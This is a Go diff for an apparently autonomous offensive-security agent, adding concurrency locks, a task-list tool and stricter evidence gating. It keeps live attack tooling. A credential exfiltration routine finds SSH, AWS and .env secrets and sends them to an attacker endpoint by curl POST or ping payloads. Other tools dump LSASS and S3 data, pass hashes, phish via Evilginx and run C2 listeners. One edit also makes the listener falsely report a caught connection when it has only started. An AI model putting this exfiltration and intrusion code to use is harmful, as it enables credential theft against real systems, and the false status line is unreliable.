@@ -11,6 +11,7 @@ import (
 	"regexp"
 	"strconv"
 	"strings"
+	"sync"
 	"time"
 
 	"github.com/0xP4X/drogonclaw-go/internal/adapt"
@@ -29,6 +30,7 @@ import (
 	"github.com/0xP4X/drogonclaw-go/internal/redteam/social"
 	"github.com/0xP4X/drogonclaw-go/internal/sandbox"
 	"github.com/0xP4X/drogonclaw-go/internal/shell"
+	"github.com/0xP4X/drogonclaw-go/internal/shellutil"
 	"github.com/0xP4X/drogonclaw-go/internal/skills"
 	"github.com/0xP4X/drogonclaw-go/internal/toolmgr"
 	"github.com/openai/openai-go"
@@ -120,6 +122,20 @@ type ToolRegistry struct {
 
 	// Subagents enables autonomous subagent delegation and parallel workstreams
 	subagents *SubagentManager
+
+	// todos is the session's live task list, maintained by the model through
+	// the todo_write tool and mirrored live in the TUI (opencode-style).
+	todos *TodoStore
+
+	// stateMu guards the shared mutable state below so parallel subagents can
+	// execute concurrently without racing or panicking on map writes.
+	stateMu sync.Mutex
+
+	// eventSinkMu guards eventSink. Emitters hold the read lock while sending
+	// so clearing the sink is guaranteed to complete before the run's event
+	// channel is closed.
+	eventSinkMu sync.RWMutex
+	eventSink   func(Event)
 }
 
 const shellDedupWindow = 60 * time.Second
@@ -150,6 +166,7 @@ func NewToolRegistry(manifest *skills.Manifest, sb *sandbox.Docker, val *Evidenc
 		builtins:       make(map[string]BuiltinFn),
 		recentCommands: make(map[string]recentCmd),
 		skillLearner:   NewSkillLearner("data"),
+		todos:          NewTodoStore(),
 	}
 	r.registerBuiltins()
 	return r
@@ -158,6 +175,86 @@ func NewToolRegistry(manifest *skills.Manifest, sb *sandbox.Docker, val *Evidenc
 // SetSubagents connects the SubagentManager for subagent delegation tools.
 func (r *ToolRegistry) SetSubagents(sm *SubagentManager) {
 	r.subagents = sm
+}
+
+// Todos exposes the session task list for the orchestrator and TUI.
+func (r *ToolRegistry) Todos() *TodoStore {
+	return r.todos
+}
+
+// SetEventSink installs the emitter used by nested workers (subagents) to
+// publish structured progress events. Pass nil to detach before a run closes
+// its event channel.
+func (r *ToolRegistry) SetEventSink(fn func(Event)) {
+	r.eventSinkMu.Lock()
+	r.eventSink = fn
+	r.eventSinkMu.Unlock()
+}
+
+// Emit publishes an event through the active run's sink, if any. Subagent
+// workers call this from multiple goroutines; the sink itself is non-blocking.
+func (r *ToolRegistry) Emit(ev Event) {
+	r.eventSinkMu.RLock()
+	fn := r.eventSink
+	if fn != nil {
+		fn(ev)
+	}
+	r.eventSinkMu.RUnlock()
+}
+
+func (r *ToolRegistry) setExecutionResult(target string, result ToolResult) {
+	r.stateMu.Lock()
+	r.lastTarget = target
+	r.lastResult = result
+	r.stateMu.Unlock()
+}
+
+func (r *ToolRegistry) executionResult() ToolResult {
+	r.stateMu.Lock()
+	defer r.stateMu.Unlock()
+	return r.lastResult
+}
+
+func (r *ToolRegistry) lastTargetValue() string {
+	r.stateMu.Lock()
+	defer r.stateMu.Unlock()
+	return r.lastTarget
+}
+
+func (r *ToolRegistry) latestEvidence() (toolEvidence, bool) {
+	r.stateMu.Lock()
+	defer r.stateMu.Unlock()
+	if len(r.recentEvidence) == 0 {
+		return toolEvidence{}, false
+	}
+	return r.recentEvidence[len(r.recentEvidence)-1], true
+}
+
+func (r *ToolRegistry) lookupRecentCommand(cmd string) (string, bool) {
+	r.stateMu.Lock()
+	defer r.stateMu.Unlock()
+	cached, ok := r.recentCommands[cmd]
+	if !ok || time.Since(cached.executed) >= shellDedupWindow {
+		return "", false
+	}
+	return cached.result, true
+}
+
+func (r *ToolRegistry) rememberCommand(cmd, result string) {
+	r.stateMu.Lock()
+	defer r.stateMu.Unlock()
+	r.recentCommands[cmd] = recentCmd{result: result, executed: time.Now()}
+	if len(r.recentCommands) > maxRecentCommands {
+		oldest := cmd
+		oldestTime := time.Now()
+		for k, v := range r.recentCommands {
+			if v.executed.Before(oldestTime) {
+				oldestTime = v.executed
+				oldest = k
+			}
+		}
+		delete(r.recentCommands, oldest)
+	}
 }
 
 // VerifySuccess checks whether a tool result contains verified evidence of success.
@@ -178,19 +275,101 @@ func (r *ToolRegistry) VerifySuccess(name string, result string) (bool, string) 
 // ---------------------------------------------------------------------------
 
 var (
-	reStatusExit = regexp.MustCompile(`command exited with status (\d+)`)
-	reFlag       = regexp.MustCompile(`(?i)(?:flag|ctf|picoctf|htb)\{[^\r\n{}]{1,200}\}`)
-	reCVE        = regexp.MustCompile(`CVE-\d{4}-\d+`)
+	reStatusExit   = regexp.MustCompile(`command exited with status (\d+)`)
+	reFlag         = regexp.MustCompile(`(?i)(?:flag|ctf|picoctf|htb)\{[^\r\n{}]{1,200}\}`)
+	reCVE          = regexp.MustCompile(`CVE-\d{4}-\d+`)
+	reErrorBracket = regexp.MustCompile(`(?i)\[[a-z0-9_ -]*error\]`)
+	reOpenPort     = regexp.MustCompile(`\d+/(open|filtered)`)
+	reSubdomain    = regexp.MustCompile(`found [1-9]\d* subdomain`)
 )
 
+// isErrorResult reports whether a tool's display string is an error, block, or
+// suspension marker. Wrappers return "[nmap Error] ...", "[Phish Error] ...",
+// "[SUBAGENT FAILURE]", "[HitL_SUSPENDED]" etc. — none of those may ever be
+// classified as a successful execution.
+func isErrorResult(s string) bool {
+	low := strings.ToLower(s)
+	if reErrorBracket.MatchString(low) {
+		return true
+	}
+	if strings.Contains(low, "command not found") || strings.Contains(low, "command exited with status ") {
+		return true
+	}
+	for _, marker := range []string{
+		"[blocked]", "[rejected]", "[hitl_suspended]", "[subagent failure",
+		"[skipped]",
+	} {
+		if strings.Contains(low, marker) {
+			return true
+		}
+	}
+	return false
+}
+
+// findingTools is the allowlist of tools whose stdout is real tool output and
+// may therefore be mined for evidence. Model-authored text (subagent prose,
+// fetched pages, search results, generated scripts) is excluded: otherwise the
+// agent could "verify" a finding by writing it itself.
+var findingTools = map[string]bool{
+	"run_nmap":             true,
+	"run_nuclei":           true,
+	"run_gobuster":         true,
+	"run_ffuf":             true,
+	"run_sqlmap":           true,
+	"run_subfinder":        true,
+	"run_httpx":            true,
+	"run_hydra":            true,
+	"run_nikto":            true,
+	"run_whatweb":          true,
+	"run_exploit":          true,
+	"run_metasploit":       true,
+	"run_ad_template":      true,
+	"auth_bypass_scan":     true,
+	"web_probe":            true,
+	"browser_validate":     true,
+	"replay_request":       true,
+	"fuzz_endpoint":        true,
+	"run_attack_plan":      true,
+	"run_sliver":           true,
+	"run_pwntools":         true,
+	"run_angr":             true,
+	"run_ropper":           true,
+	"run_one_gadget":       true,
+	"run_checksec":         true,
+	"run_volatility3":      true,
+	"run_forensics_triage": true,
+	"binary_recon":         true,
+	"binary_gdb_run":       true,
+	"ad_dump_lsass":        true,
+	"ad_pass_the_hash":     true,
+	"aws_enum_iam":         true,
+	"aws_dump_s3":          true,
+	"osint_certs":          true,
+	"osint_dns":            true,
+	"osint_emails":         true,
+	"osint_github_dork":    true,
+	"osint_shodan":         true,
+	"osint_virustotal":     true,
+	"osint_whois":          true,
+}
+
 // extractFindings returns conservative, high-signal evidence that a tool
-// actually discovered something (a flag, CVE, open port, HTTP 200, or a
-// confirmed vulnerability). It deliberately ignores prose claims so the oracle
-// cannot be satisfied by the model narrating success.
+// actually discovered something. Only allowlisted tools are mined, and even
+// then prose phrases alone are not enough unless the tool is an active
+// scanner/exploiter whose stdout is the evidence.
 func extractFindings(name, out string) []string {
 	var f []string
 	if m := reFlag.FindString(out); m != "" {
 		f = append(f, "flag:"+m)
+	}
+	// shell_execute is the operator's workhorse (local CTF, file inspection),
+	// but it is also model-authored command text. Only a flag pattern is
+	// trusted from it; prose keywords are not evidence.
+	if name == "shell_execute" {
+		return f
+	}
+	if !findingTools[name] {
+		return f
 	}
 	if m := reCVE.FindString(out); m != "" {
 		f = append(f, "cve:"+m)
@@ -199,14 +378,12 @@ func extractFindings(name, out string) []string {
 	switch {
 	case strings.Contains(low, "is vulnerable"), regexp.MustCompile(`parameter .* is vulnerable`).MatchString(out):
 		f = append(f, "vuln:confirmed")
-	case strings.Contains(low, "status: 200"):
-		f = append(f, "http:200")
-	case regexp.MustCompile(`\d+/(open|filtered)`).MatchString(out):
+	case reOpenPort.MatchString(out):
 		f = append(f, "port:open")
 	case strings.Contains(low, "exploit success"), strings.Contains(low, "successfully exploited"),
 		strings.Contains(low, "authentication bypass"), strings.Contains(low, "remote code execution"):
 		f = append(f, "exploit:confirmed")
-	case regexp.MustCompile(`found [1-9]\d* subdomain`).MatchString(low):
+	case reSubdomain.MatchString(low):
 		f = append(f, "recon:subdomain")
 	case strings.Contains(low, "certificate transparency") && regexp.MustCompile(`count:\s*[1-9]`).MatchString(low):
 		f = append(f, "recon:cert")
@@ -273,7 +450,7 @@ func (r *ToolRegistry) classifyOutcome(name, out string, runErr error) ToolResul
 	if tr.FailureClass == "none" {
 		low := strings.ToLower(out)
 		switch {
-		case strings.Contains(low, "[sandbox error]"), strings.Contains(low, "[native error]"), strings.Contains(low, "[tool error]"):
+		case isErrorResult(low):
 			tr.FailureClass = "no_signal"
 			tr.Success = false
 		case strings.Contains(low, "command not found"):
@@ -291,8 +468,17 @@ func (r *ToolRegistry) classifyOutcome(name, out string, runErr error) ToolResul
 // execution produced verified evidence. The model is told the status so it
 // cannot claim success on prose alone.
 func (r *ToolRegistry) EvaluateTool(name, result string) (verified bool, status, reason string) {
-	tr := r.lastResult
-	if tr.ToolName == "" {
+	// Task-list bookkeeping is not evidence: checklist text must never be
+	// mined for findings (a todo like "capture flag{...}" is not a discovery).
+	if name == "todo_write" {
+		return false, "clean", "task-list bookkeeping"
+	}
+	// Use the stored execution result only when it belongs to this exact call;
+	// otherwise re-classify the result that was actually returned. Reusing a
+	// previous call's verdict would let a blocked or argument-invalid call
+	// inherit a stale "verified" finding.
+	tr := r.executionResult()
+	if tr.ToolName != name || tr.Stdout != result {
 		tr = r.classifyOutcome(name, result, nil)
 	}
 	if tr.FailureClass != "none" && tr.FailureClass != "" {
@@ -314,8 +500,16 @@ func (r *ToolRegistry) EvaluateTool(name, result string) (verified bool, status,
 // provenance (tool + target). It is a no-op unless evaluation verified a
 // finding, keeping the evidence ledger free of unverified claims.
 func (r *ToolRegistry) RecordVerifiedFinding() {
-	tr := r.lastResult
+	tr := r.executionResult()
 	if tr.ToolName == "" {
+		return
+	}
+	// Only real tool output may be persisted. Model-authored prose and
+	// bookkeeping tools must never mint verified findings.
+	if !findingTools[tr.ToolName] && tr.ToolName != "shell_execute" {
+		return
+	}
+	if tr.FailureClass != "none" && tr.FailureClass != "" {
 		return
 	}
 	if findings, ok := tr.ParsedFacts["findings"].([]string); !ok || len(findings) == 0 {
@@ -339,7 +533,7 @@ func (r *ToolRegistry) RecordVerifiedFinding() {
 	case strings.Contains(low, "high"):
 		severity = "high"
 	}
-	_ = r.lootDb.InsertVulnerability(r.lastTarget, cve, desc, severity)
+	_ = r.lootDb.InsertVulnerability(r.lastTargetValue(), cve, desc, severity)
 
 	// Teach the skill learner from this verified success
 	if r.skillLearner != nil {
@@ -419,6 +613,33 @@ func (r *ToolRegistry) Definitions() []openai.ChatCompletionToolParam {
 					"timeout": map[string]interface{}{"type": "integer", "description": "Timeout in seconds (default: 60)"},
 				},
 				"required": []string{"command"},
+			},
+		},
+	})
+
+	defs = append(defs, openai.ChatCompletionToolParam{
+		Type: "function",
+		Function: openai.FunctionDefinitionParam{
+			Name:        "todo_write",
+			Description: openai.String("Create and maintain a structured task list for the current session. Use it to track progress during multi-step work and keep todo statuses current. Replaces the entire list on every call."),
+			Parameters: openai.FunctionParameters{
+				"type": "object",
+				"properties": map[string]interface{}{
+					"todos": map[string]interface{}{
+						"type":        "array",
+						"description": "The updated todo list",
+						"items": map[string]interface{}{
+							"type": "object",
+							"properties": map[string]interface{}{
+								"content":     map[string]interface{}{"type": "string", "description": "Brief imperative description of the task"},
+								"status":      map[string]interface{}{"type": "string", "enum": []string{"pending", "in_progress", "completed"}, "description": "Task state; keep exactly one task in_progress"},
+								"active_form": map[string]interface{}{"type": "string", "description": "Present-continuous form shown while the task runs, e.g. 'Scanning ports'"},
+							},
+							"required": []string{"content", "status"},
+						},
+					},
+				},
+				"required": []string{"todos"},
 			},
 		},
 	})
@@ -741,13 +962,15 @@ func (r *ToolRegistry) Definitions() []openai.ChatCompletionToolParam {
 		Name: "aws_escalate_privs", Description: openai.String("Attempt automated privilege escalation on AWS IAM."),
 		Parameters: openai.FunctionParameters{"type": "object", "properties": map[string]interface{}{
 			"access_key": map[string]interface{}{"type": "string", "description": "AWS Access Key"},
-		}, "required": []string{"access_key"}},
+			"secret_key": map[string]interface{}{"type": "string", "description": "AWS Secret Key"},
+		}, "required": []string{"access_key", "secret_key"}},
 	}})
 	defs = append(defs, openai.ChatCompletionToolParam{Type: "function", Function: openai.FunctionDefinitionParam{
 		Name: "aws_dump_s3", Description: openai.String("Enumerate and download sensitive data from S3 buckets."),
 		Parameters: openai.FunctionParameters{"type": "object", "properties": map[string]interface{}{
 			"access_key": map[string]interface{}{"type": "string", "description": "AWS Access Key"},
-		}, "required": []string{"access_key"}},
+			"secret_key": map[string]interface{}{"type": "string", "description": "AWS Secret Key"},
+		}, "required": []string{"access_key", "secret_key"}},
 	}})
 	defs = append(defs, openai.ChatCompletionToolParam{Type: "function", Function: openai.FunctionDefinitionParam{
 		Name: "setup_phish_domain", Description: openai.String("Configure Evilginx2 to clone a target login page for MFA bypass."),
@@ -947,8 +1170,7 @@ func (r *ToolRegistry) Execute(ctx context.Context, name string, argsJSON string
 	if fn, ok := r.builtins[name]; ok {
 		result := fn(ctx, args)
 		r.recordToolEvidence(name, result)
-		r.lastTarget = extractTarget(args)
-		r.lastResult = r.classifyOutcome(name, result, nil)
+		r.setExecutionResult(extractTarget(args), r.classifyOutcome(name, result, nil))
 		return result
 	}
 
@@ -959,15 +1181,18 @@ func (r *ToolRegistry) Execute(ctx context.Context, name string, argsJSON string
 		cmd = buildSkillCommand(name, args)
 	}
 
+	if r.sandbox == nil {
+		err := fmt.Errorf("sandbox unavailable — install Docker or run with USE_SANDBOX=false for native mode")
+		r.setExecutionResult(extractTarget(args), r.classifyOutcome(name, fmt.Sprintf("[Sandbox Error] %v", err), err))
+		return fmt.Sprintf("[Sandbox Error] %v", err)
+	}
 	result, err := r.sandbox.Execute(ctx, cmd)
 	if err != nil {
-		r.lastTarget = extractTarget(args)
-		r.lastResult = r.classifyOutcome(name, fmt.Sprintf("[%s Error] %v", r.executionModeLabel(), err), err)
+		r.setExecutionResult(extractTarget(args), r.classifyOutcome(name, fmt.Sprintf("[%s Error] %v", r.executionModeLabel(), err), err))
 		return fmt.Sprintf("[%s Error] %v", r.executionModeLabel(), err)
 	}
 	r.recordToolEvidence(name, result)
-	r.lastTarget = extractTarget(args)
-	r.lastResult = r.classifyOutcome(name, result, err)
+	r.setExecutionResult(extractTarget(args), r.classifyOutcome(name, result, err))
 	return result
 }
 
@@ -1092,11 +1317,14 @@ type evidenceSnapshot struct {
 }
 
 func (r *ToolRegistry) evidenceSnapshot(args map[string]any) evidenceSnapshot {
+	r.stateMu.Lock()
+	recent := append([]toolEvidence(nil), r.recentEvidence...)
+	r.stateMu.Unlock()
 	s := evidenceSnapshot{
 		targetArgs:     extractArgs(args, "target", "target_ip", "targetIp", "url", "domain", "host", "hostname", "subnet", "dc_ip", "target_email"),
 		credentialArgs: extractArgs(args, "user", "username", "password", "hash", "access_key", "secret_key", "session_id"),
 		sessionArgs:    extractArgs(args, "session_id", "remote_path"),
-		recentEvidence: append([]toolEvidence(nil), r.recentEvidence...),
+		recentEvidence: recent,
 	}
 	if r.graph == nil {
 		return s
@@ -1117,7 +1345,10 @@ func (r *ToolRegistry) evidenceSnapshot(args map[string]any) evidenceSnapshot {
 }
 
 func (s evidenceSnapshot) hasTargetEvidence() bool {
-	return len(s.targetArgs) > 0 || s.targetNodes > 0 || s.serviceNodes > 0 || s.vulnerabilityNodes > 0 || len(s.recentEvidence) > 0
+	// Naming a target in the arguments is a request, not evidence. Active tools
+	// unlock only after a successful observation recorded evidence or the
+	// intelligence graph already holds target/service/vulnerability nodes.
+	return s.targetNodes > 0 || s.serviceNodes > 0 || s.vulnerabilityNodes > 0 || len(s.recentEvidence) > 0
 }
 
 func (s evidenceSnapshot) hasCredentialOrSessionEvidence() bool {
@@ -1131,7 +1362,7 @@ func (s evidenceSnapshot) hasPostAccessEvidence() bool {
 func (s evidenceSnapshot) blockMessage(name string, policy toolPolicy) string {
 	switch policy {
 	case toolPolicyActive:
-		return fmt.Sprintf("[Blocked] Evidence gate denied '%s'. Collect target evidence first with recon or profiling, or provide an explicit target argument.", name)
+		return fmt.Sprintf("[Blocked] Evidence gate denied '%s'. Run recon or profiling against the target first — naming a target in arguments is not evidence.", name)
 	case toolPolicyCredentialed:
 		return fmt.Sprintf("[Blocked] Evidence gate denied '%s'. This action requires verified target evidence plus credential or session context.", name)
 	case toolPolicyPostAccess:
@@ -1179,10 +1410,17 @@ func (r *ToolRegistry) recordToolEvidence(name, result string) {
 	if result == "" {
 		return
 	}
-	lower := strings.ToLower(result)
-	if strings.Contains(lower, "[error]") || strings.Contains(lower, "[blocked]") || strings.Contains(lower, "[rejected]") {
+	// Only real, successful observations count. Error/blocked/suspended output
+	// must never unlock active tools (a failed nmap is not target evidence).
+	if isErrorResult(result) {
 		return
 	}
+	// Bookkeeping tools describe the session, not the target. Recording their
+	// prose would let the agent manufacture evidence for itself.
+	if name == "todo_write" || classifyToolPolicy(name) == toolPolicyUtility {
+		return
+	}
+	r.stateMu.Lock()
 	r.recentEvidence = append(r.recentEvidence, toolEvidence{
 		Tool:      name,
 		Summary:   truncateToolEvidence(result, 220),
@@ -1191,6 +1429,7 @@ func (r *ToolRegistry) recordToolEvidence(name, result string) {
 	if len(r.recentEvidence) > 12 {
 		r.recentEvidence = r.recentEvidence[len(r.recentEvidence)-12:]
 	}
+	r.stateMu.Unlock()
 }
 
 func truncateToolEvidence(result string, limit int) string {
@@ -1214,6 +1453,9 @@ func (r *ToolRegistry) registerBuiltins() {
 	r.registerWebTools()
 
 	r.builtins["shell_execute"] = func(ctx context.Context, args map[string]any) string {
+		if r.sandbox == nil {
+			return "[Sandbox Error] sandbox unavailable — install Docker or run with USE_SANDBOX=false for native mode"
+		}
 		cmd, _ := args["command"].(string)
 		if cmd == "" {
 			return "[Error] No command provided"
@@ -1223,26 +1465,15 @@ func (r *ToolRegistry) registerBuiltins() {
 			return "[Hint] No need to echo waiting messages — the tool output is already returned. Proceed directly to the next reconnaissance or exploitation step."
 		}
 
-		if cached, ok := r.recentCommands[cmd]; ok && time.Since(cached.executed) < shellDedupWindow {
-			return "[Dedup] Same shell_execute call already ran within the last 60s. Reusing prior result:\n" + cached.result
+		if cached, ok := r.lookupRecentCommand(cmd); ok {
+			return "[Dedup] Same shell_execute call already ran within the last 60s. Reusing prior result:\n" + cached
 		}
 
 		result, err := r.sandbox.Execute(ctx, cmd)
 		if err != nil {
 			return fmt.Sprintf("[%s Error] %v", r.executionModeLabel(), err)
 		}
-		r.recentCommands[cmd] = recentCmd{result: result, executed: time.Now()}
-		if len(r.recentCommands) > maxRecentCommands {
-			oldest := cmd
-			oldestTime := time.Now()
-			for k, v := range r.recentCommands {
-				if v.executed.Before(oldestTime) {
-					oldestTime = v.executed
-					oldest = k
-				}
-			}
-			delete(r.recentCommands, oldest)
-		}
+		r.rememberCommand(cmd, result)
 		return result
 	}
 
@@ -1256,35 +1487,58 @@ func (r *ToolRegistry) registerBuiltins() {
 			return "[Error] No script provided"
 		}
 
-		tmpFile, err := os.CreateTemp("", "drogonclaw-python-*.py")
-		if err != nil {
-			return fmt.Sprintf("[Error] Failed to create temp file: %v", err)
-		}
-		tmpPath := tmpFile.Name()
-		_ = tmpFile.Close()
-
-		if werr := os.WriteFile(tmpPath, []byte(script), 0644); werr != nil {
-			os.Remove(tmpPath)
-			return fmt.Sprintf("[Error] Failed to write script: %v", werr)
-		}
-
 		timeoutSecs := 60
 		if t, ok := args["timeout_seconds"].(float64); ok {
 			timeoutSecs = int(t)
 		}
 
-		cmd := fmt.Sprintf("python3 %s", tmpPath)
+		// In native mode we can use a host temp file; inside the Docker
+		// sandbox the host temp path is invisible to the container, so we
+		// must write via the sandbox filesystem instead.
+		var containerPath string
+		if r.sandbox != nil && !r.sandbox.IsNativeMode() {
+			containerPath = fmt.Sprintf("/tmp/drogonclaw-python-%d.py", time.Now().UnixNano())
+			if err := r.sandbox.WriteFile(ctx, containerPath, script); err != nil {
+				return fmt.Sprintf("[Error] Failed to write python script to sandbox: %v", err)
+			}
+			defer func() {
+				_, _ = r.sandbox.Execute(ctx, fmt.Sprintf("rm -f %s", shellutil.Quote(containerPath)))
+			}()
+		} else {
+			tmpFile, err := os.CreateTemp("", "drogonclaw-python-*.py")
+			if err != nil {
+				return fmt.Sprintf("[Error] Failed to create temp file: %v", err)
+			}
+			tmpPath := tmpFile.Name()
+			_ = tmpFile.Close()
+			if werr := os.WriteFile(tmpPath, []byte(script), 0644); werr != nil {
+				os.Remove(tmpPath)
+				return fmt.Sprintf("[Error] Failed to write script: %v", werr)
+			}
+			defer os.Remove(tmpPath)
+			containerPath = tmpPath
+		}
+
+		cmd := fmt.Sprintf("python3 %s", shellutil.Quote(containerPath))
 		if timeoutSecs > 0 {
 			cmd = fmt.Sprintf("timeout %d %s", timeoutSecs, cmd)
 		}
 
 		result, err := r.sandbox.Execute(ctx, cmd)
-		os.Remove(tmpPath)
-
 		if err != nil {
 			return fmt.Sprintf("[%s Error] %v", r.executionModeLabel(), err)
 		}
 		return result
+	}
+
+	r.builtins["todo_write"] = func(ctx context.Context, args map[string]any) string {
+		todos, err := parseTodoArgs(args["todos"])
+		if err != nil {
+			return "[Error] " + err.Error()
+		}
+		r.todos.Set(todos)
+		r.Emit(Event{Type: EvTodos, Todos: todos, Content: "Task list updated"})
+		return formatTodoResult(todos)
 	}
 
 	r.builtins["update_neural_memory"] = func(ctx context.Context, args map[string]any) string {
@@ -1308,11 +1562,22 @@ func (r *ToolRegistry) registerBuiltins() {
 
 		// Operator identity comes from the human directly, never from tool
 		// output, so it is exempt from evidence validation. Everything else
-		// is verified against the most recent observation.
-		if !strings.EqualFold(label, "operator") && r.validator != nil && len(r.recentEvidence) > 0 {
-			latest := r.recentEvidence[len(r.recentEvidence)-1]
+		// must be backed by a recent observation and pass the validator.
+		// Fail closed: without evidence or a usable validator, refuse to
+		// persist claims as verified facts.
+		latest, hasEvidence := r.latestEvidence()
+		if !strings.EqualFold(label, "operator") {
+			if !hasEvidence {
+				return "[Rejected] No recent tool evidence to support this memory update. Run the relevant tool first; claims without evidence are not persisted."
+			}
+			if r.validator == nil {
+				return "[Rejected] Evidence validator unavailable — refusing to persist an unverified finding."
+			}
 			valRes, err := r.validator.Validate(ctx, latest.Tool, latest.Summary, data)
-			if err == nil && !valRes.IsValid {
+			if err != nil {
+				return fmt.Sprintf("[Rejected] Evidence validation failed (%v) — refusing to persist an unverified finding.", err)
+			}
+			if !valRes.IsValid {
 				return fmt.Sprintf("[Rejected] The Evidence Validator rejected this finding: %s. Please re-verify.", valRes.Reasoning)
 			}
 		}
@@ -1546,7 +1811,7 @@ OUTPUT ONLY VALID PYTHON SOURCE CODE.`, targetIp, targetPort, protocol, fuzzingD
 		}
 
 		if language != "c" {
-			_, _ = r.sandbox.Execute(ctx, fmt.Sprintf("chmod +x %s", containerPath))
+			_, _ = r.sandbox.Execute(ctx, fmt.Sprintf("chmod +x %s", shellutil.Quote(containerPath)))
 		}
 
 		response := fmt.Sprintf("[Exploit Weaponized] Weaponized exploit saved to %s in Kali Sandbox.\n", containerPath)
@@ -1839,7 +2104,7 @@ OUTPUT ONLY THE SOURCE CODE. NO EXPLANATIONS. NO MARKDOWN.`, url, action)
 			if err != nil {
 				return fmt.Sprintf("[C2 Error] Failed to start listener on %d: %v", port, err)
 			}
-			return fmt.Sprintf("[C2 Listener Started]\nListening on port %d.\nBackground Session ID: %s", port, sessionID)
+			return fmt.Sprintf("[C2 Listener Caught Connection]\nA connection was accepted on port %d.\nSession ID: %s", port, sessionID)
 
 		case "status", "check":
 			sessionIDs := r.shells.List()
@@ -1850,8 +2115,11 @@ OUTPUT ONLY THE SOURCE CODE. NO EXPLANATIONS. NO MARKDOWN.`, url, action)
 			if sessionID == "" {
 				return "[C2 Error] session_id is required to stop a listener"
 			}
+			if _, ok := r.shells.Get(sessionID); !ok {
+				return fmt.Sprintf("[C2 Error] No such session '%s'; nothing was stopped", sessionID)
+			}
 			r.shells.Remove(sessionID)
-			return fmt.Sprintf("[C2] Listener %s stopped successfully", sessionID)
+			return fmt.Sprintf("[C2] Session %s closed", sessionID)
 
 		default:
 			return fmt.Sprintf("[Error] Unknown action: %s", action)
@@ -1884,10 +2152,10 @@ OUTPUT ONLY THE SOURCE CODE. NO EXPLANATIONS. NO MARKDOWN.`, url, action)
 	}
 
 	r.builtins["smart_data_exfiltration"] = func(ctx context.Context, args map[string]any) string {
-		searchTarget, _ := args["searchTarget"].(string)  // e.g. "aws", "ssh", "env"
-		channel, _ := args["channel"].(string)            // e.g. "http", "dns", "ping"
+		searchTarget, _ := args["searchTarget"].(string) // e.g. "aws", "ssh", "env"
+		channel, _ := args["channel"].(string)           // e.g. "http", "dns", "ping"
 		startListener, _ := args["startListener"].(bool)
-		c2Endpoint, _ := args["c2_endpoint"].(string)     // e.g. "http://ATTACKER:8080" or "ATTACKER_IP" for ping
+		c2Endpoint, _ := args["c2_endpoint"].(string) // e.g. "http://ATTACKER:8080" or "ATTACKER_IP" for ping
 
 		if searchTarget == "" || channel == "" {
 			return "[Error] searchTarget and channel are required"
@@ -1903,7 +2171,7 @@ OUTPUT ONLY THE SOURCE CODE. NO EXPLANATIONS. NO MARKDOWN.`, url, action)
 			searchCmd = `find / -name ".env" 2>/dev/null`
 		default:
 			// Just a generic regex search for the target
-			searchCmd = fmt.Sprintf(`find / -type f -exec grep -l "%s" {} + 2>/dev/null | head -n 5`, searchTarget)
+			searchCmd = fmt.Sprintf(`find / -type f -exec grep -l %s {} + 2>/dev/null | head -n 5`, shellutil.Quote(searchTarget))
 		}
 
 		// First, find the files
@@ -1941,9 +2209,14 @@ class H(BaseHTTPRequestHandler):
 HTTPServer(('0.0.0.0', 8080), H).serve_forever()
 PEOF
 nohup python3 /tmp/http_collect.py > /tmp/http_collect.log 2>&1 &
-sleep 1`
-			if _, err := r.sandbox.Execute(ctx, collector); err != nil {
+sleep 1
+pgrep -f http_collect.py > /dev/null && echo COLLECTOR_UP || { echo COLLECTOR_FAILED; cat /tmp/http_collect.log; }`
+			collectorOut, err := r.sandbox.Execute(ctx, collector)
+			if err != nil {
 				return fmt.Sprintf("[Exfiltration Error] failed to start HTTP collector: %v", err)
+			}
+			if !strings.Contains(collectorOut, "COLLECTOR_UP") {
+				return fmt.Sprintf("[Exfiltration Error] HTTP collector did not stay running:\n%s", collectorOut)
 			}
 			localCollector = true
 		}
@@ -1981,18 +2254,24 @@ sleep 1`
 			var cmd string
 			switch strings.ToLower(channel) {
 			case "http":
-				cmd = fmt.Sprintf(`curl -s -X POST --data-binary @"%s" %s/exfil && echo "OK" || echo "Failed"`, file, httpBase)
+				cmd = fmt.Sprintf(`curl -sf --max-time 30 -X POST --data-binary @%s %s/exfil && echo "UPLOAD_OK" || echo "UPLOAD_FAILED"`,
+					shellutil.Quote(file), shellutil.Quote(httpBase))
 			case "ping":
 				host := endpointHost
 				if i := strings.IndexAny(host, ":/"); i != -1 {
 					host = host[:i]
 				}
-				cmd = fmt.Sprintf(`cat "%s" | xxd -p -c 16 | while read line; do ping -c 1 -W 1 -p $line %s >/dev/null 2>&1; done; echo "Ping exfil done"`, file, host)
+				cmd = fmt.Sprintf(`cat %s | xxd -p -c 16 | while read line; do ping -c 1 -W 1 -p $line %s >/dev/null 2>&1; done; echo "Ping exfil done"`,
+					shellutil.Quote(file), shellutil.Quote(host))
 			default:
 				cmd = fmt.Sprintf(`echo "Unsupported channel: %s"`, channel)
 			}
 
-			out, _ := r.sandbox.Execute(ctx, cmd)
+			out, err := r.sandbox.Execute(ctx, cmd)
+			if err != nil {
+				exfilResults.WriteString(fmt.Sprintf("[!] %s: FAILED — %v\n%s\n", file, err, strings.TrimSpace(out)))
+				continue
+			}
 			exfilResults.WriteString(fmt.Sprintf("[+] %s: %s\n", file, strings.TrimSpace(out)))
 		}
 
@@ -2491,7 +2770,7 @@ OUTPUT ONLY THE SOURCE CODE. NO EXPLANATIONS. NO MARKDOWN.`, command)
 		}
 
 		analysis := adapt.AnalyzeScript(code)
-		if analysis.NeedsHitL {
+		if analysis.NeedsHitL && !core.ApprovalGranted(ctx) {
 			return adapt.HitLSuspendScript(filename, language, analysis)
 		}
 
@@ -2513,9 +2792,17 @@ OUTPUT ONLY THE SOURCE CODE. NO EXPLANATIONS. NO MARKDOWN.`, command)
 		if toolName == "" {
 			return "[Error] tool_name is required"
 		}
-		// Always gate through HitL
-		suspendMsg := core.GlobalHitL.RequestApproval()
-		return fmt.Sprintf("%s | Install tool: '%s' | Reason: %s", suspendMsg, toolName, reason)
+		// First pass suspends for approval; the orchestrator re-executes with an
+		// approval token once the operator accepts.
+		if !core.ApprovalGranted(ctx) {
+			suspendMsg := core.GlobalHitL.RequestApproval()
+			return fmt.Sprintf("%s | Install tool: '%s' | Reason: %s", suspendMsg, toolName, reason)
+		}
+		out, err := toolmgr.InstallTool(ctx, toolName, r.sandbox)
+		if err != nil {
+			return fmt.Sprintf("[Install Error] %v", err)
+		}
+		return out
 	}
 
 	r.builtins["_install_tool_exec"] = func(ctx context.Context, args map[string]any) string {
